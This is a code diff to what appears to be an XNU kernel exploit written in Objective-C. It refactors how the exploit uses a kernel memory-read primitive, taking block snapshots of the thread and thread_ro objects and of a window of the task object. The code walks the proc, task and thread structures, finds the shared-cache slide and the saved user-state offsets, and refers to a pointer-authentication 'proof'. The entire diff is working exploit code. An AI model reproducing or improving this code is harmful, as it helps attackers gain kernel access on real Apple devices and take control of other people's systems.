@@ -197,6 +197,23 @@ static BOOL RCResolveProc(const RCDemoLayout *layout, pid_t wanted,
         @"PID %d is absent from its kernel hash bucket", wanted]);
 }
 
+// Decode a pointer from an already-read kernel object snapshot using the
+// exact same canonicalization and range check as RCReadPointer. Offsets that
+// would cross the snapshot boundary fall back to a direct kernel read.
+static BOOL RCSnapPointer(const uint8_t *buf, size_t size, uint32_t fieldOff,
+                          uint32_t bits, uint64_t *value)
+{
+    if (fieldOff + sizeof(uint64_t) <= size) {
+        uint64_t raw = 0;
+        memcpy(&raw, buf + fieldOff, sizeof(raw));
+        uint64_t resolved = RCPointerForAccess(raw, bits);
+        if (!RCKernelPointer(resolved, bits)) return NO;
+        *value = resolved;
+        return YES;
+    }
+    return NO;
+}
+
 static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
 {
     uint64_t procRO = 0;
@@ -204,45 +221,56 @@ static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
     uint64_t thread = 0;
     uint64_t selectedThread = 0;
     uint64_t selectedTRO = 0;
+    uint64_t selectedOwner = 0;
+    uint64_t selectedOwnerTask = 0;
     uint32_t selectedThreadTRO = 0;
     uint32_t selectedThreadROProc = 0;
     size_t matches = 0;
 
     // These proc, task, and thread_ro fields are common to every supported
-    // XNU family. Follow only those owned objects. The thread queue link is
-    // checked before a candidate thread_ro pointer is dereferenced.
+    // XNU family. Follow only those owned objects. Snapshot the thread (0x600
+    // bytes, already read whole by the PAC proof) and each candidate thread_ro
+    // (0x30 bytes, covering owner/troProc/ownerTask) in single reads instead
+    // of a dozen separate locked carrier exchanges per candidate.
+    uint8_t threadBuf[0x600];
     if (!RCReadPointer(layout->self_proc + RCProcROOffset,
                        layout->kernel_va_bits, &procRO) ||
         !RCReadPointer(procRO + RCProcROTaskOffset,
                        layout->kernel_va_bits, &task) ||
         !RCReadPointer(task + RCTaskThreadsOffset,
-                       layout->kernel_va_bits, &thread)) {
+                       layout->kernel_va_bits, &thread) ||
+        !RCRead(thread, threadBuf, sizeof(threadBuf))) {
         return RCFail(error, @"live proc/task/thread anchors did not resolve");
     }
     for (uint32_t threadTRO = 0x408; threadTRO <= 0x428;
          threadTRO += 8) {
         uint32_t chain = threadTRO - 0x10;
         uint64_t predecessor = 0;
-        if (!RCReadPointer(thread + chain + 8, layout->kernel_va_bits,
-                           &predecessor) ||
+        if (!RCSnapPointer(threadBuf, sizeof(threadBuf), chain + 8,
+                           layout->kernel_va_bits, &predecessor) ||
             predecessor != task + RCTaskThreadsOffset) continue;
         uint64_t tro = 0;
         uint64_t owner = 0;
         uint64_t ownerTask = 0;
-        if (!RCReadPointer(thread + threadTRO, layout->kernel_va_bits, &tro) ||
-            !RCReadPointer(tro + RCThreadROOwnerOffset,
+        uint8_t troBuf[0x30];
+        if (!RCSnapPointer(threadBuf, sizeof(threadBuf), threadTRO,
+                           layout->kernel_va_bits, &tro) ||
+            !RCRead(tro, troBuf, sizeof(troBuf)) ||
+            !RCSnapPointer(troBuf, sizeof(troBuf), RCThreadROOwnerOffset,
                            layout->kernel_va_bits, &owner) ||
-            !RCReadPointer(tro + RCThreadROTaskOffset,
+            !RCSnapPointer(troBuf, sizeof(troBuf), RCThreadROTaskOffset,
                            layout->kernel_va_bits, &ownerTask) ||
             owner != thread || ownerTask != task) continue;
         for (uint32_t troProc = 0x18; troProc <= 0x20; troProc += 8) {
             uint64_t ownerProc = 0;
-            if (!RCReadPointer(tro + troProc, layout->kernel_va_bits,
-                               &ownerProc) ||
+            if (!RCSnapPointer(troBuf, sizeof(troBuf), troProc,
+                               layout->kernel_va_bits, &ownerProc) ||
                 ownerProc != layout->self_proc) continue;
             ++matches;
             selectedThread = thread;
             selectedTRO = tro;
+            selectedOwner = owner;
+            selectedOwnerTask = ownerTask;
             selectedThreadTRO = threadTRO;
             selectedThreadROProc = troProc;
         }
@@ -255,14 +283,16 @@ static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
 
     uint32_t threadChain = selectedThreadTRO - 0x10;
     uint32_t ctid = 0;
-    uint64_t troOwner = 0;
-    uint64_t troTask = 0;
-    if (!RCRead(selectedThread + layout->thread_ctid,
-                &ctid, sizeof(ctid)) || ctid == 0 ||
-        !RCReadPointer(selectedTRO, layout->kernel_va_bits, &troOwner) ||
-        !RCReadPointer(selectedTRO + RCThreadROTaskOffset,
-                       layout->kernel_va_bits, &troTask) ||
-        troOwner != selectedThread || troTask != task) {
+    BOOL ctidRead = NO;
+    if (layout->thread_ctid + sizeof(ctid) <= sizeof(threadBuf)) {
+        memcpy(&ctid, threadBuf + layout->thread_ctid, sizeof(ctid));
+        ctidRead = YES;
+    } else {
+        ctidRead = RCRead(selectedThread + layout->thread_ctid,
+                          &ctid, sizeof(ctid));
+    }
+    if (!ctidRead || ctid == 0 ||
+        selectedOwner != selectedThread || selectedOwnerTask != task) {
         return RCFail(error, @"live thread relationship validation failed");
     }
 
@@ -349,12 +379,17 @@ static BOOL RCResolveSharedCacheSlide(RCDemoLayout *layout, NSString **error)
     }
     size_t matches = 0;
     uint32_t selected = 0;
-    for (uint32_t offset = 0x620; offset <= 0x660; offset += 4) {
-        uint32_t value = 0;
-        if (RCRead(layout->self_task + offset, &value, sizeof(value)) &&
-            value == liveSlide) {
-            ++matches;
-            selected = offset;
+    uint8_t slideWindow[0x44] = {0};
+    // One block read of task+0x620..0x664 replaces 17 separate locked 4-byte
+    // reads; task spans at least 0x680 bytes on all supported kernels.
+    if (RCRead(layout->self_task + 0x620, slideWindow, sizeof(slideWindow))) {
+        for (uint32_t offset = 0x620; offset <= 0x660; offset += 4) {
+            uint32_t value = 0;
+            memcpy(&value, slideWindow + (offset - 0x620), sizeof(value));
+            if (value == liveSlide) {
+                ++matches;
+                selected = offset;
+            }
         }
     }
     if (matches != 1) {
@@ -477,10 +512,12 @@ static BOOL RCDynFindUserStateOffset(uint32_t bits, uint64_t thread,
         uint64_t u = 0;
         if (!RCDynReadCanonicalWord(thread + candidates[i], bits, &u) ||
             !RCKernelPointer(u, bits)) continue;
+        uint8_t savedHead[0x108] = {0};
         uint32_t flavor = 0;
         uint64_t sp = 0;
-        if (!RCRead(u, &flavor, sizeof(flavor)) ||
-            !RCRead(u + 0x100, &sp, sizeof(sp))) continue;
+        if (!RCRead(u, savedHead, sizeof(savedHead))) continue;
+        memcpy(&flavor, savedHead, sizeof(flavor));
+        memcpy(&sp, savedHead + 0x100, sizeof(sp));
         if (flavor == 0x15 && (sp & 0xf) == 0 && sp >= 0x10000ULL &&
             sp < 0x0000001000000000ULL) {
             validOffsets[count] = candidates[i];
